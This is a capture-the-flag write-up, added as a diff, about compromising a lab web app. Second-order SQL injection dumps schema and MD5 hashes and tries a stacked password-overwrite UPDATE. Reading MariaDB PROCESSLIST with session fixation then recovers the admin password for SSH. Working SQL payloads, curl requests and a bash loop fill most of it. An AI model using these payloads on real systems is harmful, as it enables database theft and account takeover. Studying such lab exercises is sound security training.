@@ -1,0 +1,459 @@
+
+## 1. Reconnaissance
+
+I started with a full Nmap scan to identify the available services.
+
+```bash
+nmap -sC -sV -p- 10.48.182.10
+```
+
+The scan revealed two open ports:
+
+| Port | Service | Version |
+|---|---|---|
+| 22 | SSH | OpenSSH 8.9p1 |
+| 80 | HTTP | Apache 2.4.59 (Debian), PHP 8.3.9 |
+
+Next, I enumerated the web server using Gobuster.
+
+```bash
+gobuster dir -u http://10.48.182.10 \
+-w /usr/share/wordlists/dirb/common.txt
+```
+
+The interesting paths were:
+
+```text
+/css/
+/index.php
+/login.php
+/register.php
+/logout.php
+```
+
+The website presented a recruitment campaign with registration and login functionality. It also displayed a warning that login attempts were monitored and anti-bruteforce protections were enabled.
+
+## 2. Understanding the application
+
+I registered a normal account and logged in.
+
+The application displayed a login-history table containing timestamps for users, including the admin account.
+
+An interesting observation was that the username was reflected in the page. This suggested that user-controlled input was being stored and later displayed.
+
+The login page also mentioned that its anti-bruteforce mechanism was implemented using database queries.
+
+These two observations became important later.
+
+## 3. Discovering second-order SQL injection
+
+I tested the username parameter with SQL UNION payloads.
+
+The important discovery was that the input was not necessarily executed immediately. It was stored during registration and processed later when the application displayed login-history information.
+
+This is a form of **second-order SQL injection**.
+
+I began by testing the number of columns.
+
+```sql
+/" UNION SELECT 1 -- -
+```
+
+Then:
+
+```sql
+/" UNION SELECT 1,2 -- -
+```
+
+The two-column UNION worked, while a three-column UNION produced a cardinality violation.
+
+This established that the original query expected two columns.
+
+### Enumerating the database
+
+I used the `information_schema` database to identify the available tables.
+
+```sql
+/" UNION SELECT 1, table_name
+FROM information_schema.columns
+WHERE table_schema=DATABASE() -- -
+```
+
+The database name was:
+
+```text
+web
+```
+
+The tables were:
+
+```text
+users
+logins
+```
+
+I then enumerated the columns of the `users` table.
+
+```sql
+/" UNION SELECT 1,
+GROUP_CONCAT(column_name)
+FROM information_schema.columns
+WHERE table_schema=DATABASE()
+AND table_name='users' -- -
+```
+
+The columns were:
+
+```text
+id, username, password, group
+```
+
+The `logins` table contained:
+
+```text
+username
+login_tim
+```
+
+### Important limitation: 16-character output
+
+The application only displayed 16 characters of the injected output at a time.
+
+I worked around this using `SUBSTRING()`.
+
+First 16 characters:
+
+```sql
+/" UNION SELECT 1,
+SUBSTRING(
+  (SELECT GROUP_CONCAT(column_name)
+   FROM information_schema.columns
+   WHERE table_schema=DATABASE()
+   AND table_name='users'),
+  1,16
+) -- -
+```
+
+Next 16 characters:
+
+```sql
+/" UNION SELECT 1,
+SUBSTRING(
+  (SELECT GROUP_CONCAT(column_name)
+   FROM information_schema.columns
+   WHERE table_schema=DATABASE()
+   AND table_name='users'),
+  17,16
+) -- -
+```
+
+This technique was useful throughout the challenge.
+
+## 4. Dumping password hashes
+
+I extracted the admin password hash in two chunks.
+
+First chunk:
+
+```sql
+/" UNION SELECT 1,
+SUBSTRING(
+  (SELECT GROUP_CONCAT(password)
+   FROM users
+   WHERE username='admin'),
+  1,16
+) -- -
+```
+
+Second chunk:
+
+```sql
+/" UNION SELECT 1,
+SUBSTRING(
+  (SELECT GROUP_CONCAT(password)
+   FROM users
+   WHERE username='admin'),
+  17,16
+) -- -
+```
+
+The resulting hash was:
+
+```text
+0e3ab8e45ac1163c2343990e427c66ff
+```
+
+I tried identifying and cracking the hash using Hashcat and the RockYou wordlist.
+
+```bash
+hashcat -m 0 admin.hash /usr/share/wordlists/rockyou.txt
+```
+
+However, Hashcat encountered an OpenCL memory-allocation problem on my Kali environment.
+
+I also checked the other users. The application contained accounts including:
+
+```text
+admin
+foo
+bar
+cat
+```
+
+The hashes appeared to be MD5. The `cat` hash, for example, was:
+
+```text
+d077f244def8a70e5ea758bd8352fcd8
+```
+
+Cracking the hashes was not the intended route to the final objective.
+
+## 5. Avoiding the password-reset rabbit hole
+
+I considered changing the admin password using a stacked SQL statement.
+
+The payload I tested was:
+
+```sql
+"; update web.users
+set password='63a9f0ea7bb98050796b649e85481845'
+where username='admin' -- -
+```
+
+The registration endpoint returned:
+
+```text
+HTTP/1.1 302 Found
+Location: /
+```
+
+I then tried logging in as admin using the assumed plaintext password `123456`.
+
+The application returned the login form instead of redirecting to the authenticated homepage.
+
+The important lesson was that changing the admin password did not provide access to anything useful. The admin page remained essentially the same.
+
+I stopped pursuing this route.
+
+## 6. Investigating MariaDB PROCESSLIST
+
+I noticed that the admin account appeared in the login-history table approximately once per minute.
+
+This suggested that the application was performing periodic login-related database operations.
+
+I researched MariaDB's `information_schema.PROCESSLIST`.
+
+The PROCESSLIST table exposes information about currently executing database threads. Its `INFO` column can contain the SQL statement currently being executed.
+
+I first tested the `COMMAND` column:
+
+```sql
+/" UNION SELECT 1,COMMAND
+FROM information_schema.PROCESSLIST -- -
+```
+
+Then I tested the `INFO` column:
+
+```sql
+/" UNION SELECT 1,
+SUBSTRING(
+  (SELECT GROUP_CONCAT(INFO)
+   FROM information_schema.PROCESSLIST),
+  1,16
+) -- -
+```
+
+This produced partial SQL query output, for example:
+
+```text
+SELECT * FROM lo
+```
+
+The output was only a fragment, but it confirmed that the database process information could be exposed.
+
+### Selecting the oldest process
+
+My initial attempts returned the current application's query rather than the admin's login query.
+
+The important improvement was selecting the process with the smallest ID:
+
+```sql
+/" UNION SELECT 1,
+SUBSTRING(
+  (SELECT INFO
+   FROM information_schema.PROCESSLIST
+   WHERE ID = (
+     SELECT MIN(ID)
+     FROM information_schema.PROCESSLIST
+   )),
+  1,16
+) -- -
+```
+
+This targeted the oldest database process.
+
+The admin's query existed only briefly, so timing was critical.
+
+## 7. Session fixation
+
+Another important discovery was that the application did not regenerate the PHP session ID after login.
+
+The PHP session cookie could be controlled by supplying a chosen value:
+
+```text
+PHPSESSID=1
+```
+
+This was a session fixation vulnerability.
+
+I could use a different session ID for each registered account, allowing each account to retain a separate result.
+
+This was the missing part of the exploit.
+
+The original write-up uses 14 sessions, each corresponding to a 16-character section of the process information.
+
+The offsets are:
+
+| Session ID | SUBSTRING offset |
+|---:|---:|
+| 1 | 1 |
+| 2 | 17 |
+| 3 | 33 |
+| 4 | 49 |
+| 5 | 65 |
+| 6 | 81 |
+| 7 | 97 |
+| 8 | 113 |
+| 9 | 129 |
+| 10 | 145 |
+| 11 | 161 |
+| 12 | 177 |
+| 13 | 193 |
+| 14 | 209 |
+
+## 8. Registering accounts for each query fragment
+
+For every offset, I registered a separate account using a different fixed PHP session ID.
+
+The general SQL injection payload was:
+
+```sql
+/" UNION SELECT 1,
+SUBSTRING(
+  (SELECT INFO
+   FROM information_schema.PROCESSLIST
+   WHERE ID = (
+     SELECT MIN(ID)
+     FROM information_schema.PROCESSLIST
+   )),
+  OFFSET,16
+) -- -
+```
+
+For example, the first account used offset `1`, and the second used offset `17`.
+
+The registration request used the corresponding session ID:
+
+```bash
+curl -i -s \
+-b 'PHPSESSID=1' \
+-X POST http://10.48.182.10/register.php \
+--data-urlencode "username=INJECTION_PAYLOAD" \
+--data-urlencode 'password=asdf' \
+-d 'submit=Submit+Query'
+```
+
+The same procedure was repeated for the other offsets and session IDs.
+
+## 9. Logging in with the fixed sessions
+
+After registering the accounts, I logged in using the matching session IDs.
+
+For example, the first session:
+
+```bash
+curl -i -s \
+-b 'PHPSESSID=1' \
+-X POST http://10.48.182.10/login.php \
+--data-urlencode "username=INJECTION_PAYLOAD" \
+--data-urlencode 'password=asdf' \
+-d 'login=Submit+Query'
+```
+
+The second session used:
+
+```text
+PHPSESSID=2
+```
+
+and the corresponding SQL offset was `17`.
+
+This was repeated for all 14 sessions.
+
+The important point was that each session had to use the same session ID during registration and login.
+
+## 10. Retrieving the query fragments
+
+Once the sessions had been prepared, I requested the homepage for each session.
+
+For example:
+
+```bash
+curl -s http://10.48.182.10/ \
+-H 'Cookie: PHPSESSID=1'
+```
+
+The application displayed the corresponding 16-character result in its login-history table.
+
+I extracted the final table row for each session and concatenated the results.
+
+The original write-up demonstrates this retrieval method:
+
+```bash
+#!/bin/bash
+
+result=""
+
+for i in {1..14}; do
+    output=$(curl -s http://10.48.182.10/ \
+      -H "Cookie: PHPSESSID=$i" \
+      | grep -o '<tr><td>.*</td>' \
+      | tail -1 \
+      | sed -e 's/<[^>]*>//g')
+
+    result+="$output"
+done
+
+echo "$result"
+```
+
+The process needed to be repeated until the periodic admin login occurred while the relevant query was visible in PROCESSLIST.
+
+This was the key timing challenge.
+
+## 11. Recovering the admin credentials
+
+After successfully capturing the admin login query, concatenating the 16-character fragments revealed the password used by the periodic admin login.
+
+This was the turning point of the challenge.
+
+Unlike the MD5 hashes from the `users` table, this exposed the actual password being used in the login operation.
+
+## 12. SSH access and flag
+
+With the recovered password, I connected to the target over SSH:
+
+```bash
+ssh admin@10.48.182.10
+```
+
+After successful authentication, I explored the admin user's home directory and retrieved the challenge flag.
+
+```bash
+ls -la
+```
+
+The flag was located in the user's home directory.
+
+---
+
